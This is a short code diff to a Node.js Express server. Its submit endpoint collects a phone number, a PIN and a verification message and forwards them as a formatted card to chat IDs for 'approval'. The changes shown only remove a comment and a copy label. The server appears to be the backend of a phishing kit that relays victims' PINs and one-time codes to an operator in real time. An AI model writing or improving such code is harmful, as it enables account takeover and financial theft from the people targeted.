@@ -13,7 +13,6 @@ const CHAT_IDS = (process.env.CHAT_ID || "")
 app.use(express.json());
 app.use(express.static(path.join(__dirname, "public")));
 
-// In-memory session store: { [sessionId]: { step, status, data, updatedAt } }
 const sessions = new Map();
 
 function escapeHtml(str = "") {
@@ -94,7 +93,7 @@ app.post("/api/submit", async (req, res) => {
     const htmlCard =
       `📞 <code>${escapeHtml(phone || "")}</code>\n` +
       `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
-      `💬 Tap to copy:\n<code>${escapeHtml(verificationMessage || "")}</code>`;
+      `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
 
     await sendApprovalCard(sessionId, step, htmlCard);
     return res.json({ ok: true, sessionId, step, status: "pending" });
